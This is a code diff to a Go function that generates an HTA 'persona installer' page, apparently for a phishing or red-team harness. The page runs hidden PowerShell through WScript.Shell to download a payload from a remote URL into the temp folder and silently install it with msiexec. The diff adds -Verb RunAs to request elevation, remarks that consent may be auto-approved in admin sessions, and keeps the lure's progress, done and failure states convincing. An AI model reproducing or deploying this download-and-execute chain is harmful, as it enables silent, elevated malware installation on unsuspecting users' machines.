@@ -240,16 +240,30 @@ function copyCmd() {
 // plausible generic failure state instead of a dead window (user story 23).
 //
 // Format caveat: the HTA shape is the harness candidate for this artifact;
-// gate behavior for it specifically is measured in the #9 verification run,
-// not assumed here.
+// its gate behavior was measured in the #9 release-gate runs — see
+// harness/evidence/runs/evidence-win10-20261212-01.md and
+// evidence-win11-20261212-01.md.
 func personaInstaller(p *persona.Pack, base string) string {
 	e := html.EscapeString
 	payloadURL := base + "/" + p.PayloadFile
 	downloadCmd := fmt.Sprintf(
 		`powershell.exe -NoProfile -NonInteractive -Command "(New-Object Net.WebClient).DownloadFile('%s', [IO.Path]::Combine($env:TEMP, '%s'))"`,
 		payloadURL, p.PayloadFile)
+	// Three fixes measured in the #9 release-gate run (Win10 19045, real VM):
+	//  1. An inline comma array after -ArgumentList fails to bind when
+	//     powershell.exe parses the command via -Command on Windows PowerShell
+	//     5.1; bind an array variable instead.
+	//  2. Without -Verb RunAs, a medium-IL launch (the realistic target
+	//     context: a terminal on the user's desktop) is never elevated, and
+	//     /quiet suppresses any consent UI, so the per-machine install dies
+	//     with Error 1925. -Verb RunAs requests elevation exactly once
+	//     (the consent UI itself may be auto-approved in admin sessions —
+	//     measured on Win11 audit mode, see evidence-win11-20261212-01.md).
+	//  3. The HTA renders in Trident quirks mode, where the HTML5 hidden
+	//     attribute is not honoured: states must be toggled via inline style
+	//     so progress/done/failed stay mutually exclusive.
 	installCmdPS := fmt.Sprintf(
-		`powershell.exe -NoProfile -NonInteractive -Command "$p = Start-Process msiexec -ArgumentList '/i', [IO.Path]::Combine($env:TEMP, '%s'), '/quiet', '/norestart' -Wait -PassThru; Exit $p.ExitCode"`,
+		`powershell.exe -NoProfile -NonInteractive -Command "$a = @('/i', [IO.Path]::Combine($env:TEMP, '%s'), '/quiet', '/norestart'); $p = Start-Process msiexec -Verb RunAs -ArgumentList $a -Wait -PassThru; Exit $p.ExitCode"`,
 		p.PayloadFile)
 	return fmt.Sprintf(`<!doctype html>
 <html lang="en">
@@ -269,23 +283,25 @@ func personaInstaller(p *persona.Pack, base string) string {
 <header>%s</header>
 <main>
   <p id="status">%s</p>
-  <p id="done" hidden>%s</p>
-  <p id="failed" hidden>%s</p>
+  <p id="done" style="display:none">%s</p>
+  <p id="failed" style="display:none">%s</p>
 </main>
 <script>
 (function () {
+  function show(id) { document.getElementById(id).style.display = 'block'; }
+  function hide(id) { document.getElementById(id).style.display = 'none'; }
   var sh = new ActiveXObject('WScript.Shell');
   var ok = sh.Run(%s, 0, true);
   if (ok === 0) {
     ok = sh.Run(%s, 0, true);
   }
   if (ok === 0) {
-    document.getElementById('status').hidden = true;
-    document.getElementById('done').hidden = false;
+    hide('status');
+    show('done');
     setTimeout(function () { window.close(); }, 4000);
   } else {
-    document.getElementById('status').hidden = true;
-    document.getElementById('failed').hidden = false;
+    hide('status');
+    show('failed');
   }
 })();
 </script>
